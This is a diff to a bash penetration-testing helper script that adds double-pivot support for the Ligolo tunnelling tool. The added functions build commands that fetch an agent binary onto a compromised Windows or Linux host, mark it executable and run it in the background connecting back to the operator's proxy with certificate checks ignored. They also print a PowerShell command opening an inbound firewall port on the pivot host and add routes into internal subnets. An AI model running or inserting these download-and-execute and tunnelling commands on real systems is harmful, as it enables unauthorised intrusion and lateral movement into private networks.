@@ -574,22 +574,35 @@ run_ligolo() {
     fi
 }
 
+
 ligolo_add_route() {
     local route="$1"
+    local ligolo_interface="ligolo"
     if [[ -z "$route" ]]; then
-        echo "No route specified for ligolo."
-        if [[ -z $internal_subnet ]]; then
-            echo "No internal subnet specified."
-            return
+        if [[ -z $ligolo_double_pivot ]] || [[ "$ligolo_double_pivot" != "true" ]]; then
+            echo "No route specified for ligolo."
+            if [[ -z $internal_subnet ]]; then
+                echo "No internal_subnet specified."
+                return
+            fi
+            route=$internal_subnet.0/24
+            echo "Defaulting to route $route"
+        else
+            echo "No route specified for double pivot."
+            if [[ -z $internal_subnet_02 ]]; then
+                echo "No internal_subnet_02 specified for double pivot."
+                return
+            fi
+            route=$internal_subnet_02.0/24
+            echo "Defaulting to route $route"
+            ligolo_interface="ligolo_2nd"
         fi
-        route=$internal_subnet.0/24
-        echo "Defaulting to route $route"
     fi
-    echo "Adding route $route to Ligolo interface"
+    echo "Adding route $route to Ligolo interface $ligolo_interface"
     if sudo /usr/bin/ip route show | grep -q "$route"; then
         echo "Route $route already exists."
     else
-        sudo /usr/bin/ip route add "$route" dev ligolo
+        sudo /usr/bin/ip route add "$route" dev "$ligolo_interface"
     fi
 }
 
@@ -620,18 +633,33 @@ get_ligolo_agent_commands_windows() {
 
 get_ligolo_agent_commands() {
     set_windows_temp_dir
-    ligolo_proxy_port=$(sudo ss -tnlp | grep "\"proxy\"" | awk '{print $4}' | sed -E 's/.*:([0-9]+)$/\1/')
-    echo "Ligolo proxy is running on port $ligolo_proxy_port"
-    local command="$temp_dir\\agent.exe --connect $host_ip:$ligolo_proxy_port --ignore-cert"    
+    if [[ -z "$ligolo_proxy_host" ]]; then
+        ligolo_proxy_host=$(get_host_ip)
+    fi
+    get_ligolo_proxy_port
+    local command="$temp_dir\\agent.exe --connect $ligolo_proxy_host:$ligolo_proxy_port --ignore-cert"    
     generate_windows_download "agent.exe" "$temp_dir\\agent.exe"
     echo "$command"
     agent_command="$command"
 }
 
+
+get_ligolo_proxy_port() {
+    if [[ -z "$ligolo_double_pivot" ]] || [[ "$ligolo_double_pivot" != "true" ]]; then
+        ligolo_proxy_port=$(sudo ss -tnlp | grep "\"proxy\"" | awk '{print $4}' | sed -E 's/.*:([0-9]+)$/\1/')
+        echo "Ligolo proxy is running on port $ligolo_proxy_port"
+    else
+        echo "Ligolo proxy is running in double pivot mode,"
+        echo "Ligolo port is now $ligolo_proxy_port"
+    fi
+}
+
 get_ligolo_agent_commands_linux() {
-    ligolo_proxy_port=$(sudo ss -tnlp | grep "\"proxy\"" | awk '{print $4}' | sed -E 's/.*:([0-9]+)$/\1/')
-    echo "Ligolo proxy is running on port $ligolo_proxy_port"
-    agent_command="/tmp/agent --connect $host_ip:$ligolo_proxy_port --ignore-cert &"
+    if [[ -z "$ligolo_proxy_host" ]]; then
+        ligolo_proxy_host=$(get_host_ip)
+    fi    
+    get_ligolo_proxy_port
+    agent_command="/tmp/agent --connect $ligolo_proxy_host:$ligolo_proxy_port --ignore-cert &"
     local command=$(generate_linux_download "agent" "/tmp/agent")
     command+="; chmod +x /tmp/agent;"
     command+="$agent_command"
@@ -671,16 +699,16 @@ perform_pivot_ligolo() {
         ligolo_agent_bypass
     fi
     get_ligolo_proxy_commands
-    if [[ -z $pivot_agent_ip ]]; then
+    if [[ -z $pivot_connected_ip ]]; then
         echo "Pivot agent IP not specified, unable to determine if connected"
         exit 1
     fi
-    echo "pivot_agent_ip: $pivot_agent_ip, ligolo_proxy_port: $ligolo_proxy_port"
+    echo "pivot_connected_ip: $pivot_connected_ip, ligolo_proxy_port: $ligolo_proxy_port"
     if [[ -z "$ligolo_proxy_port" ]]; then
         echo "Ligolo proxy port not found, unable to determine if connected"
         exit 1
     fi
-    if ss -tpn | grep "$pivot_agent_ip" | grep ":$ligolo_proxy_port"; then
+    if ss -tpn | grep "$pivot_connected_ip" | grep ":$ligolo_proxy_port"; then
         echo "Pivot agent is connected to Ligolo proxy."
     else
         echo "Pivot agent is not connected to Ligolo proxy."
@@ -688,4 +716,46 @@ perform_pivot_ligolo() {
     fi
     ligolo_add_route "$1"
 
+}
+
+perform_2nd_pivot() {
+    echo "Performing 2nd pivot"
+    if [[ -z $target_pivot_ip ]]; then
+        echo "Target pivot IP not specified"
+        exit 1
+    fi
+    if [[ -z $target_pivot_port ]]; then
+        target_pivot_port=11602
+        echo "Target pivot port not specified, defaulting to $target_pivot_port"
+    fi
+    enable_firewall_rule
+    get_ligolo_proxy_port
+    echo "Target pivot IP: $target_pivot_ip, Target pivot port: $target_pivot_port"
+    echo 'listener_add --addr 0.0.0.0:'"$target_pivot_port --to 127.0.0.1: $ligolo_proxy_port"
+    ligolo_proxy_port=$target_pivot_port
+    local ligolo_double_pivot=true
+    ligolo_proxy_host=$target_pivot_ip
+    if [[ "$pivot_agent_os" == *"linux"* ]]; then
+        get_ligolo_agent_commands_linux
+    fi
+    if [[ "$pivot_agent_os" == *"windows"* ]]; then
+        get_ligolo_agent_commands_windows
+        ligolo_agent_bypass
+    fi    
+    ligolo_add_route
+    echo 'tunnel_start --tun ligolo_2nd'
+
+}
+
+enable_firewall_rule() {
+    if [[ -z $target_pivot_ip ]]; then
+        echo "Target pivot IP not specified"
+        return 1
+    fi
+    if [[ -z $target_pivot_port ]]; then
+        echo "Target pivot port not specified"
+        return 1
+    fi
+    echo "Enabling firewall rule. Run it on $target_pivot_ip"
+    echo "New-NetFirewallRule -DisplayName 'Allow Ligolo' -Direction Inbound -Action Allow -Protocol TCP -LocalPort $target_pivot_port"
 }
